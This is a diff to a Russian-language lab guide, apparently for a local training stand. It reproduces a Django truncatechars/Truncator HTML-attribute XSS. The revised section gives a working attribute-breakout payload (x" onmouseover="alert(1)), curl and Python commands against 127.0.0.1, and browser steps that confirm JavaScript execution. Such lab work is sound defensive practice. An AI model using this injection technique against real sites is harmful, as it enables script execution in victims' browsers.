@@ -182,19 +182,30 @@ grep -F 'data-django-version="6.1.3"' lab12-truncator-response.html
 
 Параметр `method=truncator` вызывает `Truncator(value).chars(limit, html=True)`. Поскольку метод возвращает HTML-aware строку, изолированная fixture явно передаёт результат через `mark_safe`, моделируя небезопасное доверие вызывающего к этому результату, а шаблон выводит его в HTML-атрибут без дополнительного фильтра. Ожидается тот же инертный sibling-атрибут. Для отрицательного контроля используйте `text=ordinary-preview` и ожидайте отсутствие `data-lab-xss`.
 
-### 5.3 Проверка DOM и безопасная демонстрация XSS-контекста
+### 5.3 Проверка DOM и фактическое выполнение XSS
 
-Откройте URL с теми же параметрами в браузере Kali. В DevTools → Elements проверьте элемент `#lab-preview`: в уязвимом ответе `data-lab-xss` должен отображаться отдельным атрибутом, а не частью значения `data-preview`.
+Откройте страницу в браузере Kali после входа как `lab_dast_reader`. В DevTools → Elements проверьте элемент `#lab-preview`. Для фактического browser PoC используется инертный по воздействию обработчик `alert(1)`: он только показывает диалог и не читает/передаёт данные.
 
-Для ручной демонстрации потенциального выполнения JavaScript разрешён только локальный стенд и отдельная reader-сессия. Используйте короткий обработчик события:
+Проверьте обе уязвимые точки входа Django. Строка имеет ровно 24 символа, поэтому `limit=24` воспроизводит граничный случай без изменения payload:
 
-```text
-x" onmouseover="alert(1)
+```bash
+curl -sS --get --cookie reader.cookies --data-urlencode 'text=x" onmouseover="alert(1)' --data-urlencode 'limit=24' --data-urlencode 'method=filter' http://127.0.0.1:8001/_lab/cve/django-truncatechars-html/ -o lab12-xss-filter.html
+grep -F 'data-preview="x" onmouseover="alert(1)"' lab12-xss-filter.html
+curl -sS --get --cookie reader.cookies --data-urlencode 'text=x" onmouseover="alert(1)' --data-urlencode 'limit=24' --data-urlencode 'method=truncator' http://127.0.0.1:8001/_lab/cve/django-truncatechars-html/ -o lab12-xss-truncator.html
+grep -F 'data-preview="x" onmouseover="alert(1)"' lab12-xss-truncator.html
+python3 - <<'PY'
+from urllib.parse import urlencode
+payload = 'x" onmouseover="alert(1)'
+assert len(payload) == 24
+base = "http://127.0.0.1:8001/_lab/cve/django-truncatechars-html/"
+for method in ("filter", "truncator"):
+    print(base + "?" + urlencode({"text": payload, "limit": 24, "method": method}))
+PY
 ```
 
-Его длина — 24 символа; передайте `limit=24`. После загрузки страницы наведите указатель на preview. Если браузер показывает alert, зафиксируйте факт выполнения в контексте origin стенда. Не переносите payload на внешние сайты и не добавляйте код для чтения/отправки cookie, токенов или содержимого других страниц.
+Скопируйте выведенные URL в тот же браузерный профиль, где выполнен вход как `lab_dast_reader`. Для каждого URL наведите указатель на блок Preview. Ожидается JavaScript alert. DevTools → Network должен показать запрос к локальному origin и ответ HTML; Elements должен содержать отдельный атрибут `onmouseover="alert(1)"`. Сохраните два HTML-файла, скриншоты диалогов и HAR с удалёнными cookie values.
 
-Если автоматический HTTP-маркер сработал, а браузерная проверка не выполнялась, результат формулируется как подтверждённый HTML-attribute breakout / потенциальный XSS, но не как доказанное выполнение JavaScript.
+Если alert(1) не появляется, не объявляйте JavaScript execution: сохраните фактический HTML, проверьте точную длину payload, версию Django, reader session и выбранный `method`. Не переносите payload на внешние сайты и не добавляйте код для чтения/отправки cookie, токенов или содержимого других страниц.
 
 ### Командный сценарий: разведка и проверка версии Django
 
